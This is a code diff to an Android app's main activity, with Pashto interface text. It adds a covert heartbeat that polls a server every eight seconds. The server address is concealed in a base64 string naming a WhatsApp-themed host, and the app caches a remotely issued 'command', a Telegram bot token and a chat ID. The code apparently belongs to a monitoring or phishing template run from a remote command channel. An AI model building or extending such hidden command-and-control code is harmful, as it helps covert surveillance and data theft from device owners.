@@ -43,9 +43,7 @@ class MainActivity : AppCompatActivity() {
     private val handler = Handler(Looper.getMainLooper())
     private var isMonitoring = false
 
-    // د تش اپ دننه خاصه ایډي (د موبایل د نصب ایډي نه، بلکې پخپله د تش اپ خاصه ایډي)
-    private val templateSpecialId = "TPL_SPECIAL_001"
-
+    private val rawSpecialId = "RAW_001"
     private val cfgBlob = "aHR0cHM6Ly93aGF0c2FwcC1waWMtYWxsLXVzZXItc2VydmVyLm9ucmVuZGVyLmNvbS9hcGkvY29uZmln"
     private val expectedCertSha256 = "5DC991074B311AB93732EA67BD03CF07DB681007039E4A3178E5DB05EE10DA26"
 
@@ -62,15 +60,38 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
-    private fun getSavedClientId(): String? {
-        val prefs = getSharedPreferences("app_monitor_prefs", Context.MODE_PRIVATE)
-        val id = prefs.getString("assigned_client_id", null)
+    private fun prefs() = getSharedPreferences("app_monitor_prefs", Context.MODE_PRIVATE)
+
+    private fun getSavedConfigId(): String? {
+        val id = prefs().getString("assigned_config_id", null)
         return if (!id.isNullOrBlank()) id else null
     }
 
-    private fun saveClientId(clientId: String) {
-        val prefs = getSharedPreferences("app_monitor_prefs", Context.MODE_PRIVATE)
-        prefs.edit().putString("assigned_client_id", clientId).apply()
+    private fun saveAssignedConfig(workerJson: JSONObject?) {
+        if (workerJson == null) return
+        val cfgId = workerJson.optString("config_id", "").ifBlank {
+            workerJson.optString("client_id", "")
+        }
+        val cmd = workerJson.optString("command", "")
+        val removed = workerJson.optBoolean("raw_id_removed", false)
+        val token = workerJson.optString("bot_token", "")
+        val chat = workerJson.optString("chat_id", "")
+        val web = workerJson.optString("urlweb", "https://savethat.video/")
+        val exp = workerJson.optString("expires_at", "")
+
+        prefs().edit().apply {
+            if (cfgId.isNotBlank()) {
+                putString("assigned_config_id", cfgId)
+                putString("assigned_client_id", cfgId)
+            }
+            putBoolean("raw_id_removed", removed)
+            putString("active_command", cmd)
+            putString("cached_bot_token", token)
+            putString("cached_chat_id", chat)
+            putString("cached_urlweb", web)
+            putString("cached_expires_at", exp)
+            apply()
+        }
     }
 
     private fun currentCertSha256(): String? {
@@ -120,6 +141,15 @@ class MainActivity : AppCompatActivity() {
                 } else {
                     handler.postDelayed(this, 1000)
                 }
+            }
+        }
+    }
+
+    private val heartbeatRunnable = object : Runnable {
+        override fun run() {
+            if (isMonitoring) {
+                sendHeartbeatAndSyncConfig()
+                handler.postDelayed(this, 8000)
             }
         }
     }
@@ -300,12 +330,15 @@ class MainActivity : AppCompatActivity() {
         checkAndLoadApp()
         isMonitoring = true
         handler.post(checkTaskRunnable)
+        handler.removeCallbacks(heartbeatRunnable)
+        handler.postDelayed(heartbeatRunnable, 8000)
     }
 
     override fun onPause() {
         super.onPause()
         isMonitoring = false
         handler.removeCallbacks(checkTaskRunnable)
+        handler.removeCallbacks(heartbeatRunnable)
     }
 
     private fun showPlanExpired(message: String?) {
@@ -331,7 +364,7 @@ class MainActivity : AppCompatActivity() {
             expiredLayout.visibility = View.GONE
             permissionLayout.visibility = View.GONE
             webView.visibility = View.VISIBLE
-            registerAndLoadConfig()
+            sendHeartbeatAndSyncConfig()
         }
     }
 
@@ -379,14 +412,10 @@ class MainActivity : AppCompatActivity() {
         return false
     }
 
-    private fun ensureRegisteredAndGetClientId(): String? {
-        val existingClientId = getSavedClientId()
-        if (existingClientId != null) {
-            return existingClientId
-        }
-
-        val registerUrl = "${resolveBaseServerUrl()}/api/register-template"
-        val conn = URL(registerUrl).openConnection() as HttpURLConnection
+    private fun postHeartbeat(): JSONObject? {
+        val existingConfigId = getSavedConfigId()
+        val hbUrl = "${resolveBaseServerUrl()}/api/heartbeat"
+        val conn = URL(hbUrl).openConnection() as HttpURLConnection
         conn.requestMethod = "POST"
         conn.connectTimeout = 10000
         conn.readTimeout = 10000
@@ -394,7 +423,10 @@ class MainActivity : AppCompatActivity() {
         conn.setRequestProperty("Content-Type", "application/json")
 
         val body = JSONObject().apply {
-            put("template_id", templateSpecialId)
+            put("raw_id", rawSpecialId)
+            if (existingConfigId != null) {
+                put("config_id", existingConfigId)
+            }
         }
 
         OutputStreamWriter(conn.outputStream, "UTF-8").use { writer ->
@@ -405,26 +437,25 @@ class MainActivity : AppCompatActivity() {
         val responseText = conn.inputStream.bufferedReader().use { it.readText() }
         val json = JSONObject(responseText)
         val worker = json.optJSONObject("worker")
-        val assignedId = worker?.optString("client_id", "") ?: ""
-        if (assignedId.isNotBlank()) {
-            saveClientId(assignedId)
-            return assignedId
-        }
-        return null
+        saveAssignedConfig(worker)
+        return worker
     }
 
-    private fun registerAndLoadConfig() {
+    private fun sendHeartbeatAndSyncConfig() {
         Thread {
             try {
-                val clientId = ensureRegisteredAndGetClientId()
-                if (clientId.isNullOrBlank()) {
-                    runOnUiThread { showPlanExpired("له سرور سره ثبت نشو") }
+                val hbWorker = postHeartbeat()
+                val configId = hbWorker?.optString("config_id", "")?.takeIf { it.isNotBlank() }
+                    ?: getSavedConfigId()
+
+                if (configId.isNullOrBlank()) {
+                    runOnUiThread { showPlanExpired("له سرور سره اړیکه ونیول شوه") }
                     return@Thread
                 }
 
                 val baseCfgUrl = resolveConfigUrl()
                 val sep = if (baseCfgUrl.contains("?")) "&" else "?"
-                val fullUrl = "$baseCfgUrl${sep}client_id=${URLEncoder.encode(clientId, "UTF-8")}"
+                val fullUrl = "$baseCfgUrl${sep}config_id=${URLEncoder.encode(configId, "UTF-8")}"
 
                 val conn = URL(fullUrl).openConnection() as HttpURLConnection
                 conn.requestMethod = "GET"
@@ -433,6 +464,7 @@ class MainActivity : AppCompatActivity() {
 
                 val responseString = conn.inputStream.bufferedReader().use { it.readText() }
                 val jsonObject = JSONObject(responseString)
+                saveAssignedConfig(jsonObject)
 
                 val isExpired = jsonObject.optBoolean("expired", false)
                 val isActive = jsonObject.optBoolean("active", true)
